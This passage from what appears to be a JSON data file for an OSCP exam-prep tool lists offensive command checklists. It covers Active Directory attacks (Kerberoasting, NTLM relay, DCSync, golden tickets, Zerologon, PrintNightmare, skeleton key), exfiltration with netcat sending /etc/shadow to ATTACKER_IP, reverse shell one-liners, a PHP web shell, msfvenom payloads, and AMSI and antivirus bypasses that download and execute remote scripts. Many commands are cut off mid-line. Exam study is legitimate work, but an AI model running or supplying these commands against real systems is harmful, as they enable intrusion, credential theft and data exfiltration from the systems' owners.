+   "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip"
+  ]
+ },
+ {
+  "id": "v4-ad-10-review",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Consolidate findings and decide the next move",
+  "cmds": [
+   "Open the ◈ Findings page and read the AD overview"
+  ]
+ },
+ {
+  "id": "v3-ade-4",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Conditional: domain trusts",
+  "cmds": [
+   "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'CN=System,DC=domain,DC=local' '(object"
+  ]
+ },
+ {
+  "id": "v3-ade-7",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Conditional: Group Policy and SYSVOL secrets",
+  "cmds": [
+   "nxc smb $DC_IP -u user -p 'password' -d domain.local -M gpp_autologin -M gpp_password"
+  ]
+ },
+ {
+  "id": "v3-ade-8",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Conditional: Machine Account Quota",
+  "cmds": [
+   "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M maq"
+  ]
+ },
+ {
+  "id": "v4-ad-12-services",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Work the services each host runs",
+  "cmds": [
+   "Tick each open port in the Services panel, then work the listed guides",
+   "nxc mssql $IP -u user -p 'password' -d domain.local"
+  ]
+ },
+ {
+  "id": "v3-ad-2a",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Windows-host enumeration from a foothold",
+  "cmds": [
+   "powershell -ep bypass\n. .\\PowerView.ps1",
+   "Get-DomainUser -Properties samaccountname,description | fl"
+  ]
+ },
+ {
+  "id": "v4-ad-14-localpriv",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Escalate to local admin on the foothold host",
+  "cmds": [
+   "whoami /priv && whoami /groups",
+   "Work the Windows Privilege Escalation section, then return here"
+  ]
+ },
+ {
+  "id": "v4-ad-15-move",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Move to the next host, and repeat",
+  "cmds": [
+   "nxc smb $SUBNET -u user -p 'password' -d domain.local --continue-on-success",
+   "Re-collect BloodHound as the new identity and re-read the path to Domain Admin"
+  ]
+ },
+ {
+  "id": "v4-ad-13-reenum",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Re-enumerate on every new credential or host",
+  "cmds": [
+   "Add the new credential to Loot, set it active, then re-run steps 4 → 9",
+   "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip"
+  ]
+ },
+ {
+  "id": "v3-ade-1",
+  "phase": "AD Set: Unauthenticated Fallback",
+  "title": "Unauthenticated enumeration — fallback only",
+  "cmds": [
+   "nxc smb $DC_IP -u '' -p '' --rid-brute 10000"
+  ]
+ },
+ {
+  "id": "v3-ade-3",
+  "phase": "Reference: AD Enumeration Tooling",
+  "title": "windapsearch — alternative LDAP enumerator",
+  "cmds": [
+   "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --privileged-users"
+  ]
+ },
+ {
+  "id": "v4-ad-ref-bhqueries",
+  "phase": "Reference: AD Enumeration Tooling",
+  "title": "BloodHound queries — attack-path reference",
+  "cmds": [
+   "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
+   "MATCH p=(u:User {owned:true})-[*1..]->(g:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}) RETURN p"
+  ]
+ },
+ {
+  "id": "v3-ad-newcred-loop",
+  "phase": "AD Set: Credential Attacks",
+  "title": "New cred? Do this first — spray + BloodHound consult",
+  "cmds": [
+   "nxc smb $SUBNET -u user -p 'password' --continue-on-success",
+   "nxc smb $SUBNET -u user -p 'password' --local-auth --continue-on-success",
+   "# BloodHound GUI: right-click the new principal > Mark as Owned, then run 'Shortest Path from Owned Principals"
+  ]
+ },
+ {
+  "id": "v3-ad-3",
+  "phase": "AD Set: Credential Attacks",
+  "title": "Kerberoasting",
+  "cmds": [
+   "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+   "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt"
+  ]
+ },
+ {
+  "id": "v3-ad-4",
+  "phase": "AD Set: Credential Attacks",
+  "title": "AS-REP Roasting",
+  "cmds": [
+   "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
+   "impacket-GetNPUsers domain.local/ -dc-ip $DC_IP -usersfile users.txt -no-pass -format hashcat -outputfile asre",
+   "hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt"
+  ]
+ },
+ {
+  "id": "v3-ad-5",
+  "phase": "AD Set: Credential Attacks",
+  "title": "Password spraying",
+  "cmds": [
+   "nxc smb $DC_IP -u 'user' -p 'password' --pass-pol",
+   "nxc smb $DC_IP -u users.txt -p 'Password123!' -d domain.local --continue-on-success"
+  ]
+ },
+ {
+  "id": "v3-ad-6",
+  "phase": "AD Set: Credential Attacks",
+  "title": "Pass-the-hash & hash cracking",
+  "cmds": [
+   "nxc smb $IP -u user -p 'password' --local-auth",
+   "nxc smb $IP -u user -p 'password' -d domain.local",
+   "impacket-psexec domain.local/user:password@$IP"
+  ]
+ },
+ {
+  "id": "v3-ad-6a",
+  "phase": "AD Set: Credential Attacks",
+  "title": "NTLM relay attacks",
+  "cmds": [
+   "nxc smb $SUBNET --gen-relay-list targets.txt",
+   "sudo responder -I tun0 -dwv",
+   "impacket-ntlmrelayx -tf targets.txt -smb2support"
+  ]
+ },
+ {
+  "id": "v3-ad-6b",
+  "phase": "AD Set: Credential Attacks",
+  "title": "Credential dumping from compromised hosts",
+  "cmds": [
+   "impacket-secretsdump domain.local/user:password@$IP"
+  ]
+ },
+ {
+  "id": "v3-sa-postwin",
+  "phase": "AD Set: Windows Post-Exploitation",
+  "title": "Windows post-exploit — dump creds, check domain, pivot",
+  "cmds": [
+   "impacket-secretsdump ./user:'password'@$IP",
+   "cmdkey /list",
+   "systeminfo | findstr /i \"domain\"",
+   "nltest /dsgetdc:domain.local"
+  ]
+ },
+ {
+  "id": "v3-ad-7",
+  "phase": "AD Set: Lateral Movement",
+  "title": "PsExec / WMI / WinRM",
+  "cmds": [
+   "nxc smb $SUBNET -u user -p 'password' -d domain.local",
+   "impacket-psexec domain.local/user:password@$IP"
+  ]
+ },
+ {
+  "id": "v3-ad-8",
+  "phase": "AD Set: Lateral Movement",
+  "title": "Pivoting with Ligolo-ng",
+  "cmds": [
+   "clip ipconfig /all",
+   "ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
+   "clip C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert"
+  ]
+ },
+ {
+  "id": "v3-ad-9",
+  "phase": "AD Set: Lateral Movement",
+  "title": "Chisel & SSH tunneling (alternatives)",
+  "cmds": [
+   "chisel server -p 8000 --reverse",
+   "./chisel client ATTACKER_IP:8000 R:socks",
+   "proxychains4 nxc smb 172.16.0.10"
+  ]
+ },
+ {
+  "id": "v3-ad-9a",
+  "phase": "AD Set: Lateral Movement",
+  "title": "RDP for lateral movement",
+  "cmds": [
+   "xfreerdp /v:$IP /u:domain.local\\\\admin /p:password /clipboard /cert-ignore /dynamic-resolution",
+   "clip whoami /all"
+  ]
+ },
+ {
+  "id": "v3-ad-9b",
+  "phase": "AD Set: Lateral Movement",
+  "title": "SMB share pillaging",
+  "cmds": [
+   "smbclient //$DC_IP/SYSVOL -U 'user%password' -c 'recurse;prompt;mget *'",
+   "smbclient //$DC_IP/NETLOGON -U 'user%password' -c 'recurse;prompt;mget *'",
+   "find . -name '*.ps1' -o -name '*.bat' -o -name '*.vbs' -o -name '*.xml' | xargs grep -li 'password' 2>/dev/nul"
+  ]
+ },
+ {
+  "id": "v3-ad-10",
+  "phase": "AD Set: Domain Escalation",
+  "title": "ACL abuse (GenericAll, GenericWrite, WriteDACL)",
+  "cmds": [
+   "net rpc password 'targetuser' 'NewPassword123!' -U 'domain.local/compromised%password' -S $DC_IP",
+   "net rpc group addmem 'Domain Admins' 'compromised' -U 'domain.local/compromised%password' -S $DC_IP"
+  ]
+ },
+ {
+  "id": "v3-ad-11",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Constrained & unconstrained delegation",
+  "cmds": [
+   "impacket-findDelegation domain.local/user:password -dc-ip $DC_IP",
+   "impacket-getST -spn cifs/dc.domain.local -impersonate Administrator domain.local/svc_account:password -dc-ip $",
+   "export KRB5CCNAME=Administrator.ccache",
+   "impacket-psexec -k -no-pass domain.local/Administrator@dc.domain.local"
+  ]
+ },
+ {
+  "id": "v3-ad-12",
+  "phase": "AD Set: Domain Escalation",
+  "title": "AD CS (Certificate Services) abuse",
+  "cmds": [
+   "certipy-ad find -u user@domain.local -p 'password' -dc-ip $DC_IP -vulnerable -stdout",
+   "certipy-ad req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-NAME' -template 'VulnTemplate' -upn 'a",
+   "certipy-ad auth -pfx administrator.pfx -dc-ip $DC_IP"
+  ]
+ },
+ {
+  "id": "v3-ad-13",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Shadow Credentials",
+  "cmds": [
+   "certipy-ad shadow auto -u compromised@domain.local -p 'password' -account 'targetcomputer$' -dc-ip $DC_IP"
+  ]
+ },
+ {
+  "id": "v3-ad-14",
+  "phase": "AD Set: Domain Escalation",
+  "title": "DCSync — dump all domain hashes",
+  "cmds": [
+   "impacket-secretsdump domain.local/user:password@$IP",
+   "impacket-secretsdump domain.local/user:password@$IP -just-dc-user Administrator"
+  ]
+ },
+ {
+  "id": "v3-ad-15",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Golden & Silver Tickets",
+  "cmds": [
+   "impacket-lookupsid domain.local/user:password@$IP",
+   "impacket-ticketer -nthash <KRBTGT_HASH> -domain-sid <DOMAIN_SID> -domain domain.local Administrator",
+   "export KRB5CCNAME=Administrator.ccache",
+   "impacket-psexec -k -no-pass domain.local/Administrator@dc.domain.local"
+  ]
+ },
+ {
+  "id": "v3-ad-15a",
+  "phase": "AD Set: Domain Escalation",
+  "title": "GPP / cPassword (Group Policy Preferences)",
+  "cmds": [
+   "nxc smb $DC_IP -u 'user' -p 'password' -M gpp_password",
+   "impacket-Get-GPPPassword domain.local/user:password@$IP"
+  ]
+ },
+ {
+  "id": "v3-ad-15b",
+  "phase": "AD Set: Domain Escalation",
+  "title": "LAPS password reading",
+  "cmds": [
+   "nxc ldap $DC_IP -u 'user' -p 'password' -M laps",
+   "nxc smb $IP -u user -p 'LAPSpassword' --local-auth"
+  ]
+ },
+ {
+  "id": "v3-ad-15c",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Resource-Based Constrained Delegation (RBCD)",
+  "cmds": [
+   "impacket-addcomputer domain.local/user:password -computer-name 'FAKECOMP$' -computer-pass 'Password123!' -dc-i",
+   "python3 rbcd.py -delegate-from 'FAKECOMP$' -delegate-to 'TARGET$' -action write domain.local/user:password -dc",
+   "impacket-getST -spn cifs/target.domain.local -impersonate Administrator domain.local/'FAKECOMP$':'Password123!",
+   "export KRB5CCNAME=Administrator.ccache && impacket-psexec -k -no-pass domain.local/Administrator@target.domain"
+  ]
+ },
+ {
+  "id": "v3-ad-16",
+  "phase": "AD Set: Domain Escalation",
+  "title": "AD set proof capture — ALL machines",
+  "cmds": [
+   "impacket-psexec domain.local/Administrator@$IP -hashes :'<HASH>'",
+   "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig"
+  ]
+ },
+ {
+  "id": "v3-adx-0",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Overpass-the-hash / pass-the-key",
+  "cmds": [
+   "impacket-getTGT domain.local/user -hashes :NTLM_HASH -dc-ip $DC_IP",
+   "export KRB5CCNAME=user.ccache",
+   "impacket-psexec -k -no-pass domain.local/user@target.domain.local"
+  ]
+ },
+ {
+  "id": "v3-adx-1",
+  "phase": "AD Set: Domain Escalation",
+  "title": "GPO abuse for domain escalation",
+  "cmds": [
+   "python3 pyGPOAbuse.py domain.local/user:password -dc-ip $DC_IP -gpo-id 'GPO_GUID' -command 'net localgroup adm"
+  ]
+ },
+ {
+  "id": "v3-adx-2",
+  "phase": "AD Set: Domain Escalation",
+  "title": "noPac (CVE-2021-42278/42287)",
+  "cmds": [
+   "nxc smb $DC_IP -u user -p 'password' -d domain.local -M nopac",
+   "python3 noPac.py domain.local/user:password -dc-ip $DC_IP -dc-host dc01 --impersonate Administrator -dump"
+  ]
+ },
+ {
+  "id": "v3-adx-3",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Zerologon (CVE-2020-1472)",
+  "cmds": [
+   "python3 zerologon_tester.py dc01 $DC_IP",
+   "python3 cve-2020-1472-exploit.py dc01 $DC_IP",
+   "impacket-secretsdump -just-dc -no-pass domain.local/'dc01$'@$IP",
+   "python3 restorepassword.py domain.local/dc01@dc01 -target-ip $IP -hexpass '<ORIGINAL_HEX>'"
+  ]
+ },
+ {
+  "id": "v3-adx-4",
+  "phase": "AD Set: Domain Escalation",
+  "title": "PrintNightmare (CVE-2021-1675/34527)",
+  "cmds": [
+   "impacket-rpcdump $IP | grep -i 'MS-RPRN\\|MS-PAR'",
+   "python3 CVE-2021-1675.py domain.local/user:password@$IP '\\\\ATTACKER_IP\\share\\evil.dll'"
+  ]
+ },
+ {
+  "id": "v3-adx-5",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Coercion attacks — PetitPotam & DFSCoerce",
+  "cmds": [
+   "impacket-ntlmrelayx -t http://ca-server/certsrv/certfnsh.asp -smb2support --adcs --template DomainController",
+   "python3 PetitPotam.py ATTACKER_IP $DC_IP",
+   "certipy-ad auth -pfx dc01.pfx -dc-ip $DC_IP"
+  ]
+ },
+ {
+  "id": "v3-adx-6",
+  "phase": "AD Set: Domain Escalation",
+  "title": "LSASS credential dump methods",
+  "cmds": [
+   "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
+   "impacket-secretsdump domain.local/user:password@$IP"
+  ]
+ },
+ {
+  "id": "v3-adx-7",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Mimikatz reference commands",
+  "cmds": [
+   "privilege::debug",
+   "sekurlsa::logonpasswords"
+  ]
+ },
+ {
+  "id": "v3-adx-8",
+  "phase": "AD Set: Domain Escalation",
+  "title": "AD persistence — Skeleton Key & DSRM",
+  "cmds": [
+   "privilege::debug\nmisc::skeleton",
+   "nxc smb $DC_IP -u Administrator -p 'mimikatz' -d domain.local"
+  ]
+ },
+ {
+  "id": "v3-adx-9",
+  "phase": "AD Set: Domain Escalation",
+  "title": "KrbRelayUp — local privesc via Kerberos relay",
+  "cmds": [
+   "KrbRelayUp.exe relay -Domain domain.local -CreateNewComputerAccount -ComputerName FAKEPC$ -ComputerPassword 'P",
+   "KrbRelayUp.exe spawn -m rbcd -d domain.local -dc dc01.domain.local -cn FAKEPC$ -cp 'P@ssw0rd!'"
+  ]
+ },
+ {
+  "id": "v3-adx-10",
+  "phase": "AD Set: Domain Escalation",
+  "title": "ADCS ESC1-ESC8 deep dive",
+  "cmds": [
+   "certipy-ad find -u user@domain.local -p 'password' -dc-ip $DC_IP -vulnerable -stdout",
+   "certipy-ad req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-Name' -template 'VulnTemplate' -upn ad",
+   "certipy-ad auth -pfx administrator.pfx -dc-ip $DC_IP"
+  ]
+ },
+ {
+  "id": "v3-adx-11",
+  "phase": "AD Set: Domain Escalation",
+  "title": "ForceChangePassword abuse",
+  "cmds": [
+   "net rpc password 'targetuser' 'NewPassword123!' -U 'domain.local/compromised%password' -S $DC_IP",
+   "nxc smb $DC_IP -u targetuser -p 'NewPassword123!' -d domain.local"
+  ]
+ },
+ {
+  "id": "v3-ref-0",
+  "phase": "Reference: File Transfers",
+  "title": "Linux file transfers",
+  "cmds": [
+   "python3 -m http.server 80",
+   "wget http://ATTACKER_IP/tool -O /tmp/tool && chmod +x /tmp/tool"
+  ]
+ },
+ {
+  "id": "v3-ref-1",
+  "phase": "Reference: File Transfers",
+  "title": "Windows file transfers",
+  "cmds": [
+   "certutil -urlcache -f http://ATTACKER_IP/tool.exe C:\\Windows\\Temp\\tool.exe",
+   "powershell -c \"iwr http://ATTACKER_IP/tool.exe -OutFile C:\\Windows\\Temp\\tool.exe\"",
+   "impacket-smbserver share . -smb2support",
+   "copy \\\\ATTACKER_IP\\share\\tool.exe C:\\Windows\\Temp\\"
+  ]
+ },
+ {
+  "id": "v3-ref-1a",
+  "phase": "Reference: File Transfers",
+  "title": "Base64 file transfer (no network tools needed)",
+  "cmds": [
+   "base64 -w0 tool.exe > tool.b64 && cat tool.b64",
+   "echo '<BASE64_STRING>' | base64 -d > /tmp/tool && chmod +x /tmp/tool",
+   "certutil -decode encoded.b64 C:\\Windows\\Temp\\tool.exe"
+  ]
+ },
+ {
+  "id": "v3-ref-1b",
+  "phase": "Reference: File Transfers",
+  "title": "Exfiltration techniques",
+  "cmds": [
+   "nc -lvnp 9001 > loot.txt",
+   "nc ATTACKER_IP 9001 < /etc/shadow"
+  ]
+ },
+ {
+  "id": "v3-ref-2",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Reverse shell one-liners",
+  "cmds": [
+   "bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1",
+   "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER_IP 443 >/tmp/f",
+   "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('ATTACKER_IP',443);$s=$c.GetStream();[byte[]]$b=0..655"
+  ]
+ },
+ {
+  "id": "v3-ref-3",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Web shells & bind shells",
+  "cmds": [
+   "echo '<?php system($_GET[\"cmd\"]); ?>' > cmd.php",
+   "nc -lvnp 4444 -e /bin/sh"
+  ]
+ },
+ {
+  "id": "v3-ref-3a",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Upgrading & stabilising shells",
+  "cmds": [
+   "rlwrap nc -lvnp 443",
+   "python3 -c 'import pty;pty.spawn(\"/bin/bash\")' && export TERM=xterm",
+   "stty raw -echo; fg"
+  ]
+ },
+ {
+  "id": "v3-shell-3",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Credentialed shells — cred or hash → shell",
+  "cmds": [
+   "nxc smb $IP -u user -p 'password'",
+   "evil-winrm -i $IP -u user -p 'password'",
+   "impacket-psexec domain.local/user:password@$IP"
+  ]
+ },
+ {
+  "id": "v3-shell-0",
+  "phase": "Reference: Shells & Payloads",
+  "title": "msfvenom payload generation reference",
+  "cmds": [
+   "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
+   "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f elf -o rev.elf",
+   "nc -lvnp 443"
+  ]
+ },
+ {
+  "id": "v3-shell-1",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Alternative language reverse shells",
+  "cmds": [
+   "perl -e 'use Socket;$i=\"ATTACKER_IP\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,s"
+  ]
+ },
+ {
+  "id": "v3-shell-2",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Windows reverse shells without PowerShell",
+  "cmds": [
+   "certutil -urlcache -f http://ATTACKER_IP/nc64.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\nc.exe ATTACKER_IP",
+   "start /b C:\\Windows\\Temp\\rev.exe"
+  ]
+ },
+ {
+  "id": "v3-pivot-0",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "Ligolo-ng — the pivot to reach for first",
+  "cmds": [
+   "ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
+   "clip C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
+   "nmap --reason -sT -Pn -p 21,22,80,139,445,3389,5985 172.16.0.0/24",
+   "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp"
+  ]
+ },
+ {
+  "id": "v3-ref-3b",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "Proxychains configuration",
+  "cmds": [
+   "sudo sed -i 's/^socks4 /#socks4 /' /etc/proxychains4.conf && echo 'socks5 127.0.0.1 1080' | sudo tee -a /etc/p",
+   "proxychains4 nmap -sT -Pn -p 21,22,80,445,3389 172.16.0.10"
+  ]
+ },
+ {
+  "id": "v3-ref-3c",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "SSH reverse tunneling",
+  "cmds": [
+   "ssh -R 9050 user@ATTACKER_IP",
+   "ssh -R 8080:172.16.0.10:80 user@ATTACKER_IP"
+  ]
+ },
+ {
+  "id": "v3-ref-3d",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "Double pivoting (multi-hop)",
+  "cmds": [
+   "ligolo-agent -connect ATTACKER_IP:11601 -ignore-cert",
+   "listener_add --addr 0.0.0.0:11602 --to 127.0.0.1:11601",
+   "ligolo-agent -connect PIVOT1_IP:11602 -ignore-cert",
+   "sudo ip route add 10.10.0.0/24 dev ligolo"
+  ]
+ },
+ {
+  "id": "v3-ref-3e",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "socat relay & port forwarding",
+  "cmds": [
+   "socat TCP-LISTEN:8080,fork TCP:172.16.0.10:80",
+   "wget http://ATTACKER_IP/socat -O /tmp/socat && chmod +x /tmp/socat"
+  ]
+ },
+ {
+  "id": "v3-ref-3f",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "netsh portproxy — native Windows port forward (no upload)",
+  "cmds": [
+   "netsh interface portproxy add v4tov4 listenport=13306 listenaddress=0.0.0.0 connectport=3306 connectaddress=IN",
+   "netsh advfirewall firewall add rule name=\"pp\" dir=in action=allow protocol=TCP localport=13306",
+   "netsh interface portproxy show all"
+  ]
+ },
+ {
+  "id": "v3-ref-4",
+  "phase": "Reference: Password Cracking",
+  "title": "Hashcat modes & cracking",
+  "cmds": [
+   "hashid2 '<HASH>'",
+   "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt",
+   "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule"
+  ]
+ },
+ {
+  "id": "v3-ref-4a",
+  "phase": "Reference: Password Cracking",
+  "title": "Custom wordlists & rules",
+  "cmds": [
+   "cewl http://$IP -d 3 -m 5 --with-numbers -w custom-words.txt",
+   "hashcat -m 1000 hashes.txt custom-words.txt -r /usr/share/hashcat/rules/best66.rule -r /usr/share/hashcat/rule",
+   "hashid '<hash>'",
+   "hash-identifier"
+  ]
+ },
+ {
+  "id": "v3-pwd-0",
+  "phase": "Reference: Password Cracking",
+  "title": "Hash identification",
+  "cmds": [
+   "hashid2 '<HASH>'",
+   "hashid2 -c '<HASH>'"
+  ]
+ },
+ {
+  "id": "v3-pwd-1",
+  "phase": "Reference: Password Cracking",
+  "title": "Hashcat modes — complete reference table",
+  "cmds": [
+   "hashcat -m 1000 hash.txt wordlist.txt",
+   "hashcat -m 1800 hash.txt wordlist.txt"
+  ]
+ },
+ {
+  "id": "v3-pwd-2",
+  "phase": "Reference: Password Cracking",
+  "title": "AD & Kerberos hash modes",
+  "cmds": [
+   "hashcat -m 5600 hash.txt wordlist.txt",
+   "hashcat -m 13100 hash.txt wordlist.txt",
+   "hashcat -m 18200 hash.txt wordlist.txt"
+  ]
+ },
+ {
+  "id": "v3-pwd-3",
+  "phase": "Reference: Password Cracking",
+  "title": "Offline cracking workflow",
+  "cmds": [
+   "hashcat -m <MODE> hash.txt /usr/share/wordlists/rockyou.txt",
+   "hashcat -m <MODE> hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+   "cewl http://$IP -d 3 -m 5 --with-numbers -w cewl-words.txt",
+   "hashcat -m <MODE> hash.txt cewl-words.txt -r /usr/share/hashcat/rules/best66.rule"
+  ]
+ },
+ {
+  "id": "v3-pwd-files",
+  "phase": "Reference: Password Cracking",
+  "title": "Cracking files (*2john) — SSH keys, KeePass, zip, office, pdf, shadow",
+  "cmds": [
+   "ssh2john id_rsa > ssh.hash && john ssh.hash --wordlist=/usr/share/wordlists/rockyou.txt",
+   "john <file>.hash --show"
+  ]
+ },
+ {
+  "id": "v3-pwd-4",
+  "phase": "Reference: Password Cracking",
+  "title": "Online brute force — hydra & medusa",
+  "cmds": [
+   "hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 4",
+   "hydra -l admin -P passwords.txt $IP http-post-form '/login:username=^USER^&password=^PASS^:F=Invalid' -t 10"
+  ]
+ },
+ {
+  "id": "v3-ref-5",
+  "phase": "Reference: AV Evasion",
+  "title": "Basic AV bypass techniques",
+  "cmds": [
+   "x86_64-w64-mingw32-gcc shell.c -o shell.exe -lws2_32",
+   "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/script.ps1')\""
+  ]
+ },
+ {
+  "id": "v3-ref-5a",
+  "phase": "Reference: AV Evasion",
+  "title": "AMSI bypass for PowerShell",
+  "cmds": [
+   "$a=[Ref].Assembly.GetTypes();ForEach($b in $a){if($b.Name -like '*iUtils'){$c=$b}};$d=$c.GetFields('NonPublic,",
+   "powershell -ep bypass -nop -c \"IEX(IWR http://ATTACKER_IP/amsi-bypass.ps1 -UseBasicParsing)\""
+  ]
+ },
+ {
+  "id": "v3-av-0",
+  "phase": "Reference: AV Evasion",
+  "title": "LOLBAS — Living Off the Land Binaries (Windows)",
+  "cmds": [
+   "certutil -urlcache -f http://ATTACKER_IP/payload.exe C:\\Windows\\Temp\\payload.exe",
+   "mshta http://ATTACKER_IP/payload.hta"
+  ]
+ },
+ {
+  "id": "v3-av-1",
+  "phase": "Reference: AV Evasion",
+  "title": "AppLocker bypass techniques",
+  "cmds": [
+   "$ExecutionContext.SessionState.LanguageMode",
+   "copy payload.exe C:\\Windows\\Tasks\\payload.exe && C:\\Windows\\Tasks\\payload.exe"
+  ]
+ },
+ {
+  "id": "v3-av-2",
+  "phase": "Reference: AV Evasion",
+  "title": "Obfuscation techniques for evasion",
+  "cmds": [
+   "echo -n 'IEX(command here)' | iconv -t UTF-16LE | base64 -w0",
+   "powershell -ep bypass -enc <BASE64_STRING>"
+  ]
+ },
+ {
+  "id": "v3-av-3",
+  "phase": "Reference: AV Evasion",
+  "title": "Process injection & migration basics",
+  "cmds": [
+   "powershell -ep bypass -c \"[System.Reflection.Assembly]::Load([System.IO.File]::ReadAllBytes('C:\\Windows\\Temp\\t"
+  ]
+ },
+ {
+  "id": "v3-ref-7a",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "I'm stuck — emergency checklist",
+  "cmds": [
+   "Re-read ALL nmap output — did you miss a port, a version, or a script finding?",
+   "Check page source, robots.txt, sitemap.xml, /.git/, /.svn/, /backup/, /.DS_Store",
+   "Try ALL found credentials on EVERY service (SSH, FTP, SMB, web, RDP, WinRM, database)",
+   "Re-run directory brute force with a DIFFERENT wordlist (big.txt, common.txt, raft-large)"
+  ]
+ },
+ {
+  "id": "v3-ref-7b",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "When to use your Metasploit attempt",
+  "cmds": [
+   "Save Metasploit for a machine you CANNOT crack manually after 2+ hours of trying",
+   "Remember: multi/handler catching msfvenom payload = Metasploit use. Even 'nc' catching msfvenom stageless payl",
+   "Best use: a complex multi-step exploit with a reliable public MSF module that's painful to run by hand"
+  ]
+ },
+ {
+  "id": "v3-ref-7c",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "Exam note-taking & time tracking",
+  "cmds": [
+   "script -a oscp-exam/machine-$(date +%H%M).log",
+   "flameshot gui",
+   "echo '## Machine: $IP\\n### Initial Access\\n### Privilege Escalation\\n### Proof' >> oscp-exam/notes.md"
+  ]
+ },
+ {
+  "id": "v3-ref-7d",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "Exam submission process",
+  "cmds": [
+   "Verify EVERY proof.txt screenshot shows: proof.txt content + whoami + hostname + IP",
+   "For AD set: verify you have separate proof screenshots from EACH machine, not just DC",
+   "Export report as PDF — open it and verify ALL screenshots render correctly",
+   "Upload to https://upload.offsec.com within 24 hours of exam end"
+  ]
+ },
+ {
+  "id": "v3-strat-0",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "PrivEsc stuck protocol",
+  "cmds": [
+   "Linux: sudo -l | SUID: find / -perm -4000 | caps: getcap -r / | cron: cat /etc/crontab | pspy",
+   "Windows: whoami /priv | whoami /groups | systeminfo | wmic service list brief",
+   "BOTH: try every password found so far on every user (su user / runas /user:name cmd)"
+  ]
+ },
+ {
+  "id": "v3-strat-1",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "AD set stuck protocol",
+  "cmds": [
+   "Re-import BloodHound data and check: shortest path to DA, Kerberoastable, AS-REPRoastable, constrained delegat",
+   "nxc smb <ALL_AD_IPS> -u <ALL_USERS> -p <ALL_PASSWORDS> -d domain.local --continue-on-success",
+   "certipy-ad find -u user@domain.local -p 'password' -dc-ip $IP -vulnerable"
+  ]
+ },
+ {
+  "id": "v3-strat-2",
+  "phase": "Reference: Exam Strategy & Decision Support",
+  "title": "Exam mental models — think like this",
+  "cmds": [
+   "RULE 1: Enumerate harder before you exploit. If exploit fails, you missed something in enum.",
+   "RULE 2: Try every credential everywhere. Found a password on machine A? Try it on B, C, and the AD set.",
+   "RULE 4: Low-hanging fruit first. Full port scan → easy services → web enum → known CVEs → then get creative.",
